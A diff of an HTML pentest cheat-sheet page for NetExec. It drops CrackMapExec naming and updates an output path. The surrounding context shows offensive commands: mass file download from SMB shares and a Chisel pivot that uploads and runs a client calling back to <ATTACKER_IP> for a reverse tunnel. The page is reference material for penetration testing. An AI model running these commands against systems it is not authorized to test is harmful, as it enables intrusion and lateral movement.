@@ -3,8 +3,8 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>NetExec / CrackMapExec — Corey Clay</title>
-<meta name="description" content="NetExec (nxc) and CrackMapExec reference — SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS and VNC auth, enumeration, spraying, dumping, and lateral-movement modules.">
+<title>NetExec — Corey Clay</title>
+<meta name="description" content="NetExec (nxc) reference — SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS and VNC auth, enumeration, spraying, dumping, and lateral-movement modules.">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,500;0,600;0,700;0,800;1,400&display=swap" rel="stylesheet">
@@ -166,8 +166,8 @@
 
 <div class="cs-hero wrap">
   <p class="kicker"><a href="tools-utilities.html">&lsaquo; tools &amp; utilities</a> &nbsp;/&nbsp; // swiss-army-of-nxc</p>
-  <h1>NetExec / CrackMapExec</h1>
-  <p>NetExec (the successor to CrackMapExec) is the Swiss-army knife for post-foothold AD work — one tool for every protocol: SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS and VNC. Covers auth, enumeration, password and hash spraying, relay-list generation, Kerberos attacks (ASREPRoast, Kerberoasting, delegation hunting), credential dumping (SAM, LSA, NTDS, LSASS modules, DPAPI, SCCM), BloodHound integration, and the full pentest workflow.</p>
+  <h1>NetExec</h1>
+  <p>NetExec (nxc) is the Swiss-army knife for post-foothold AD work — one tool for every protocol: SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS and VNC. Covers auth, enumeration, password and hash spraying, relay-list generation, Kerberos attacks (ASREPRoast, Kerberoasting, delegation hunting), credential dumping (SAM, LSA, NTDS, LSASS modules, DPAPI, SCCM), BloodHound integration, and the full pentest workflow.</p>
 </div>
 
 <nav class="sec-nav" aria-label="Jump to section">
@@ -190,7 +190,7 @@
 </nav>
 
 <main class="wrap">
-<p>NetExec (nxc) is the successor to CrackMapExec (cme). All commands below use <code>nxc</code> syntax. Supported protocols: SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS, VNC.</p>
+<p>All commands below use <code>nxc</code> syntax. Supported protocols: SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP, WMI, NFS, VNC.</p>
 <hr />
 <h2 id="core-usage-global-options">Core Usage &amp; Global Options</h2>
 <pre><code class="language-bash">## View all protocols
@@ -542,7 +542,7 @@ nxc smb &lt;TARGET&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' --spider &lt;SHARE&gt; 
 ## spider_plus module — JSON inventory of all accessible files
 nxc smb &lt;TARGET&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' -M spider_plus -o EXCLUDE_DIR=IPC$,print$,NETLOGON,SYSVOL
 nxc smb &lt;TARGET&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' -M spider_plus -o READ_ONLY=false         # Download all files
-## Output: /tmp/cme_spider_plus/&lt;IP&gt;.json
+## Output: /tmp/nxc_hosted/nxc_spider_plus/&lt;IP&gt;.json
 </code></pre>
 <h3>SMB Credential Dumping (Requires Admin)</h3>
 <pre><code class="language-bash">## SAM hashes
@@ -935,18 +935,18 @@ nxc vnc &lt;TARGET&gt; --vnc-sleep 5
 </code></pre>
 <hr />
 <h2 id="proxychains-chisel-integration">Proxychains + Chisel Integration</h2>
-<pre><code class="language-bash">## Use CME through a pivot host to reach internal networks
+<pre><code class="language-bash">## Use NetExec through a pivot host to reach internal networks
 ## 1. Start Chisel server on attacker (reverse tunnel mode)
 ./chisel server --reverse
 
-## 2. Upload Chisel to compromised host via CME
+## 2. Upload Chisel to compromised host via NetExec
 nxc smb &lt;PIVOT_IP&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' --put-file ./chisel.exe \\Windows\\Temp\\chisel.exe
 
 ## 3. Execute Chisel client on pivot host
 nxc smb &lt;PIVOT_IP&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' -x &quot;C:\Windows\Temp\chisel.exe client &lt;ATTACKER_IP&gt;:8080 R:socks&quot;
 
 ## 4. Configure proxychains (/etc/proxychains.conf → socks5 127.0.0.1 1080)
-## 5. Run CME through proxychains
+## 5. Run NetExec through proxychains
 proxychains4 -q nxc smb &lt;INTERNAL_TARGET&gt; -u &lt;USER&gt; -p '&lt;PASS&gt;' --shares
 
 ## Alternative: Chisel server on target, client on attacker
@@ -993,7 +993,6 @@ nxc smb &lt;NETWORK&gt;/24 -u &lt;USER&gt; -H '&lt;HASH&gt;' --continue-on-succe
 <ul>
 <li><a href="https://github.com/Pennyw0rth/NetExec">NetExec GitHub</a></li>
 <li><a href="https://www.netexec.wiki/">NetExec Wiki</a></li>
-<li><a href="https://github.com/Porchetta-Industries/CrackMapExec">CrackMapExec (legacy)</a></li>
 </ul>
 </main>
 
